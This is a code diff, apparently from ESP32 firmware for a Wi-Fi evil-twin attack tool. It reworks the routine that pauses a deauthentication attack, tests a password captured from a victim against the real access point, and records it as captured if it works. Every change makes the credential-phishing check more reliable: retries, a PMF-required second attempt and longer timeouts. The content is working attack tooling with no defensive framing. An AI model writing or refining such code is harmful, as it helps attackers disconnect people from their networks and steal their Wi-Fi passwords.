@@ -4188,61 +4188,70 @@ static void et_verify_task(void *arg) {
     (void)arg;
     s_et_deauth_pause = true;
     s_et_deauth_stop = true;
-    for (int i = 0; i < 50 && s_et_deauth_running; i++) vTaskDelay(pdMS_TO_TICKS(20));
-    vTaskDelay(pdMS_TO_TICKS(500));
+    for (int i = 0; i < 100 && s_et_deauth_running; i++) vTaskDelay(pdMS_TO_TICKS(20));
+    vTaskDelay(pdMS_TO_TICKS(800));
     esp_wifi_disconnect();
     vTaskDelay(pdMS_TO_TICKS(400));
-    wifi_config_t cfg;
-    memset(&cfg, 0, sizeof(cfg));
-    int slen = (int)strlen(s_et_ssid); if (slen > 32) slen = 32;
-    memcpy(cfg.sta.ssid, s_et_ssid, (size_t)slen);
-    int plen = (int)strlen(s_et_verify_pass); if (plen > 64) plen = 64;
-    memcpy(cfg.sta.password, s_et_verify_pass, (size_t)plen);
-    cfg.sta.channel = s_et_channel;
-    cfg.sta.bssid_set = 1;
-    memcpy(cfg.sta.bssid, s_et_bssid, 6);
-    cfg.sta.scan_method = WIFI_FAST_SCAN;
-    cfg.sta.threshold.authmode = WIFI_AUTH_OPEN;
-    cfg.sta.pmf_cfg.capable = true;
-    cfg.sta.pmf_cfg.required = false;
-    s_et_discon_events = 0;
-    s_et_last_reason = 0;
-    esp_wifi_set_config(WIFI_IF_STA, &cfg);
-    esp_wifi_connect();
-    int waited = 0;
-    while (s_et_verify_state == 1 && waited < 15000 && s_et_active) {
-        if (s_sta_connected) break;
-        if (s_et_discon_events > 0) {
-            int r = s_et_last_reason;
-            if (r == 3 || r == 8) { s_et_discon_events = 0; }
-            else break;
-        }
+
+    int attempt = 0;
+    while (attempt < 2 && s_et_verify_state == 1 && s_et_active) {
+        wifi_config_t cfg;
+        memset(&cfg, 0, sizeof(cfg));
+        int slen = (int)strlen(s_et_ssid); if (slen > 32) slen = 32;
+        memcpy(cfg.sta.ssid, s_et_ssid, (size_t)slen);
+        int plen = (int)strlen(s_et_verify_pass); if (plen > 64) plen = 64;
+        memcpy(cfg.sta.password, s_et_verify_pass, (size_t)plen);
+        cfg.sta.channel = s_et_channel;
+        cfg.sta.bssid_set = 1;
+        memcpy(cfg.sta.bssid, s_et_bssid, 6);
+        cfg.sta.scan_method = WIFI_ALL_CHANNEL_SCAN;
+        cfg.sta.sort_method = WIFI_CONNECT_AP_BY_SIGNAL;
+        cfg.sta.threshold.authmode = WIFI_AUTH_OPEN;
+        cfg.sta.pmf_cfg.capable = true;
+        cfg.sta.pmf_cfg.required = (attempt == 1);
+        s_et_discon_events = 0;
+        s_et_last_reason = 0;
+        esp_wifi_set_config(WIFI_IF_STA, &cfg);
         vTaskDelay(pdMS_TO_TICKS(200));
-        waited += 200;
-    }
-    if (s_et_verify_state == 1) {
+        esp_wifi_connect();
+        int waited = 0;
+        while (s_et_verify_state == 1 && waited < 12000 && s_et_active) {
+            if (s_sta_connected) break;
+            if (s_et_discon_events > 0) {
+                int r = s_et_last_reason;
+                if (r == 3 || r == 8) { s_et_discon_events = 0; }
+                else break;
+            }
+            vTaskDelay(pdMS_TO_TICKS(200));
+            waited += 200;
+        }
         if (s_sta_connected) {
             s_et_verify_state = 2;
             snprintf(s_et_verify_msg, sizeof(s_et_verify_msg), "Correct password");
             et_add_captured(s_et_verify_pass);
+            break;
+        }
+        int r = s_et_last_reason;
+        if (r == 201 || r == 210 || r == 211 || r == 212) {
+            s_et_verify_state = 4;
+            snprintf(s_et_verify_msg, sizeof(s_et_verify_msg), "AP not found on channel %d", s_et_channel);
+            break;
+        }
+        attempt++;
+        if (attempt < 2) {
+            esp_wifi_disconnect();
+            vTaskDelay(pdMS_TO_TICKS(500));
         } else {
-            int r = s_et_last_reason;
-            if (r == 201 || r == 210 || r == 211 || r == 212) {
+            if (waited >= 12000) {
                 s_et_verify_state = 4;
-                snprintf(s_et_verify_msg, sizeof(s_et_verify_msg), "AP not found on channel %d", s_et_channel);
-            } else if (waited >= 15000) {
-                s_et_verify_state = 4;
-                snprintf(s_et_verify_msg, sizeof(s_et_verify_msg), "Timeout - AP not reachable");
+                snprintf(s_et_verify_msg, sizeof(s_et_verify_msg), "Timeout - AP not reachable (reason %d)", r);
             } else {
                 s_et_verify_state = 3;
                 snprintf(s_et_verify_msg, sizeof(s_et_verify_msg), "Wrong password (reason %d)", r);
             }
         }
     }
-    if (s_sta_connected) {
-        esp_wifi_disconnect();
-        vTaskDelay(pdMS_TO_TICKS(300));
-    }
+    if (s_sta_connected) { esp_wifi_disconnect(); vTaskDelay(pdMS_TO_TICKS(300)); }
     if (s_et_active) {
         s_et_deauth_stop = false;
         s_et_deauth_pause = false;
